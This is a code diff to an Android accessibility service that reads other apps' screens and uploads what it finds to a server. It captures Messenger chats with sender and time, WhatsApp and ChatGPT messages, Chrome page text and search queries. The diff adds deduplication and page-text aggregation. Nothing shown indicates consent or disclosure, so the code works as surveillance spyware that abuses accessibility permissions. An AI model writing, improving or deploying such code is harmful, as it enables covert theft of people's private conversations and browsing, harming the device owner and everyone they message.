@@ -29,7 +29,6 @@ class MyAccessibilityService : AccessibilityService() {
 
     private var lastSender = "Unknown"
     private var lastTime = "Unknown"
-
     private fun getSignature(app: String, type: String, content: String): Int {
         return (app + type + content).hashCode()
     }
@@ -174,8 +173,6 @@ class MyAccessibilityService : AccessibilityService() {
             // 1. IMPROVED CHAT DETECTION (Messenger specific)
             if (currentApp.contains("orca")) {
                 val currentChatTitle = findChatTitle(rootNode)
-
-                // If the chat title changed OR we just opened the app
                 if (currentChatTitle != lastChatId && currentChatTitle != "HeaderNotFound") {
                     android.util.Log.d("VIBECHECK", "Chat switched to: $currentChatTitle. Muting backlog...")
                     lastChatId = currentChatTitle
@@ -196,14 +193,35 @@ class MyAccessibilityService : AccessibilityService() {
 
             dfs(rootNode, currentApp, searched, received, sent, messengerLogs)
 
-            // 2. CHROME LOGIC
-            if (searched.isNotEmpty()) {
-                sendToServer(currentApp, "SEARCHED", searched.distinct().joinToString(" "))
+            // 2. CHROME LOGIC (Aggregated Fix)
+            if (currentApp.contains("chrome")) {
+                // Collect all meaningful text found in this scan into one block
+                // We filter out short fragments like "Store" or "AirFiber" (length < 30)
+                val aggregatedPageContent = received
+                    .filter { it.length > 30 }
+                    .distinct()
+                    .joinToString("\n\n")
+
+                if (aggregatedPageContent.isNotEmpty()) {
+                    val signature = aggregatedPageContent.hashCode()
+                    if (!seenContentSignatures.contains(signature)) {
+                        sendToServer(currentApp, "PAGE_CONTENT", aggregatedPageContent)
+                        seenContentSignatures.add(signature)
+                    }
+                }
+
+                // Handle search queries separately if they exist
+                if (searched.isNotEmpty()) {
+                    val searchSignature = searched.distinct().joinToString(" ").hashCode()
+                    if (!seenContentSignatures.contains(searchSignature)) {
+                        sendToServer(currentApp, "SEARCHED", searched.distinct().joinToString(" "))
+                        seenContentSignatures.add(searchSignature)
+                    }
+                }
             }
 
-            // 3. MESSENGER LOGIC (The Fix)
-            if (currentApp.contains("orca")) {
-                // Step A: Collect all signatures from this screen
+            // 3. MESSENGER LOGIC
+            else if (currentApp.contains("orca")) {
                 messengerLogs
                     .sortedBy { if (it.second == "Me") 0 else 1 }
                     .distinctBy { it.first }
@@ -211,25 +229,34 @@ class MyAccessibilityService : AccessibilityService() {
                         val signature = (currentApp + content).hashCode()
 
                         if (isFirstScanForChat) {
-                            // Mark as "already seen" so we don't log them as new later
                             seenContentSignatures.add(signature)
                         } else {
-                            // Only send if it's NOT the first scan
                             sendToServer(currentApp, "CHAT", content, sender, time)
                         }
                     }
 
-                // Step B: Once we've seen the screen once, allow future messages to be logged
                 if (messengerLogs.isNotEmpty()) {
                     isFirstScanForChat = false
                 }
             }
 
-            // 4. GENERIC LOGIC
+            // 4. GENERIC LOGIC (WhatsApp, ChatGPT, etc.)
             else {
-                sent.distinct().forEach { msg -> sendToServer(currentApp, "SENT", msg) }
+                sent.distinct().forEach { msg ->
+                    val signature = (currentApp + msg).hashCode()
+                    if (!seenContentSignatures.contains(signature)) {
+                        sendToServer(currentApp, "SENT", msg)
+                        seenContentSignatures.add(signature)
+                    }
+                }
                 received.distinct().forEach { msg ->
-                    if (msg.length > 3) sendToServer(currentApp, "RECEIVED", msg)
+                    if (msg.length > 3) {
+                        val signature = (currentApp + msg).hashCode()
+                        if (!seenContentSignatures.contains(signature)) {
+                            sendToServer(currentApp, "RECEIVED", msg)
+                            seenContentSignatures.add(signature)
+                        }
+                    }
                 }
             }
 
